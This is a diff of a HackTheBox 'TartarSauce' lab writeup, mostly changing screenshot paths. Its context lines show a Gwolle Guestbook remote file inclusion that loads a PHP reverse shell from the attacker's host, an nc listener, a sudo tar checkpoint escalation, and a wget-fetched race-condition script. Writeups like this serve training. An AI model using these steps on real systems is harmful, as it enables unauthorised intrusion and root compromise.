@@ -1,4 +1,3 @@
-
 # HTB: TartarSauce — Writeup
 
 **Target:** `10.129.1.185`
@@ -6,7 +5,7 @@
 **OS:** Linux (Ubuntu 16.04)
 **Attacker shell prompt:** `┌──(iamwhoiam㉿stp369)-[~/TartarSauce]` / `└─$`
 
-![Machine info](screenshots/01-machine-info.png)
+![Machine info](images/01-machine-info.png)
 
 ## Summary
 
@@ -21,7 +20,7 @@ TartarSauce is a medium Linux box that chains a WordPress plugin Remote File Inc
 └─$ nmap -sV -sC -T4 10.129.1.185
 ```
 
-![Nmap scan](screenshots/02-nmap.png)
+![Nmap scan](images/02-nmap.png)
 
 ```
 PORT   STATE SERVICE VERSION
@@ -43,7 +42,7 @@ Only HTTP is open. `robots.txt` already leaks several interesting subpaths under
 └─$ gobuster dir -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x txt,php,html -u http://10.129.1.185
 ```
 
-![Gobuster on webroot](screenshots/03-gobuster-root.png)
+![Gobuster on webroot](images/03-gobuster-root.png)
 
 ```
 index.html           (Status: 200) [Size: 10766]
@@ -56,7 +55,7 @@ webservices          (Status: 301) [Size: 318] [--> http://10.129.1.185/webservi
 └─$ gobuster dir -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x txt,php,html -u http://10.129.1.185/webservices
 ```
 
-![Gobuster on /webservices](screenshots/04-gobuster-webservices.png)
+![Gobuster on /webservices](images/04-gobuster-webservices.png)
 
 ```
 wp                   (Status: 301) [Size: 321] [--> http://10.129.1.185/webservices/wp/]
@@ -64,7 +63,7 @@ wp                   (Status: 301) [Size: 321] [--> http://10.129.1.185/webservi
 
 A WordPress install at `/webservices/wp/`.
 
-![WordPress test blog](screenshots/05-wp-test-blog.png)
+![WordPress test blog](images/05-wp-test-blog.png)
 
 ### Fingerprinting the vulnerable plugin
 
@@ -84,7 +83,7 @@ The readme identifies the **Gwolle Guestbook** plugin, version `2.3.10` (deliber
 └─$ nano php-reverse-shell.php
 ```
 
-![Editing the reverse shell](screenshots/06-php-reverse-shell.png)
+![Editing the reverse shell](images/06-php-reverse-shell.png)
 
 Set the connect-back parameters:
 
@@ -107,7 +106,7 @@ Hosted it locally:
 └─$ curl http://10.129.1.185/webservices/wp/wp-content/plugins/gwolle-gb/frontend/captcha/ajaxresponse.php?abspath=http://10.10.14.203/
 ```
 
-![Triggering the RFI](screenshots/07-rfi-trigger.png)
+![Triggering the RFI](images/07-rfi-trigger.png)
 
 The vulnerable endpoint includes `$abspath . 'frontend/captcha/ajaxresponse.php'` from the attacker-controlled host, so it fetches and executes `php-reverse-shell.php` straight off the attacker's Python web server.
 
@@ -118,7 +117,7 @@ The vulnerable endpoint includes `$abspath . 'frontend/captcha/ajaxresponse.php'
 └─$ sudo rlwrap nc -lvnp 369
 ```
 
-![Catching the shell](screenshots/08-nc-catch.png)
+![Catching the shell](images/08-nc-catch.png)
 
 ```
 connect to [10.10.14.203] from (UNKNOWN) [10.129.1.185] 57626
@@ -146,7 +145,7 @@ A `sudo -l`-style enumeration (run earlier in the session) showed `www-data` cou
 www-data@TartarSauce:/$ sudo -u onuma tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash
 ```
 
-![Pivot to onuma and grab the user flag](screenshots/09-onuma-shell-userflag.png)
+![Pivot to onuma and grab the user flag](images/09-onuma-shell-userflag.png)
 
 ```
 onuma@TartarSauce:/$ cd ~
@@ -173,7 +172,7 @@ Enumeration of `onuma`'s home directory and cron jobs revealed a root-run backup
 └─$ nano .b.sh
 ```
 
-![Writing the race-condition script](screenshots/10-bsh-script.png)
+![Writing the race-condition script](images/10-bsh-script.png)
 
 ```bash
 #!/bin/bash
@@ -231,7 +230,7 @@ The idea: wait for the next backup archive to land in `/var/tmp`, swap out the w
 └─$ python3 -m http.server 8000
 ```
 
-![Serving the script](screenshots/11-http-server.png)
+![Serving the script](images/11-http-server.png)
 
 ```
 onuma@TartarSauce:/tmp$ wget http://10.10.14.203:8000/.b.sh
@@ -239,7 +238,7 @@ onuma@TartarSauce:/tmp$ chmod +x .b.sh
 onuma@TartarSauce:/tmp$ ./.b.sh
 ```
 
-![Fetching, chmod +x, and running the script](screenshots/12-wget-target.png)
+![Fetching, chmod +x, and running the script](images/12-wget-target.png)
 
 ### Winning the race
 
@@ -249,7 +248,7 @@ File changed... copying here
 Waiting for new logs...
 ```
 
-![Race output and leaked flag in the integrity log](screenshots/13-race-output.png)
+![Race output and leaked flag in the integrity log](images/13-race-output.png)
 
 ```
 ------------------------------------------------------------------------
@@ -279,7 +278,7 @@ A permission error on one file under `monstra-3.0.4/public/uploads/` caused `tar
 db447af11f1642be429bde53468cead5
 ```
 
-![Machine solved](screenshots/14-solved.png)
+![Machine solved](images/14-solved.png)
 
 ## 4. Takeaways
 
@@ -297,4 +296,5 @@ db447af11f1642be429bde53468cead5
 - `sudo tar --checkpoint-action` (GTFOBins technique)
 - a custom bash race-condition watcher script (`.b.sh`)
 
-
+---
+*Writeup based on a lab exercise against a retired HackTheBox machine. IP addresses and flag hashes shown are specific to this lab instance.*
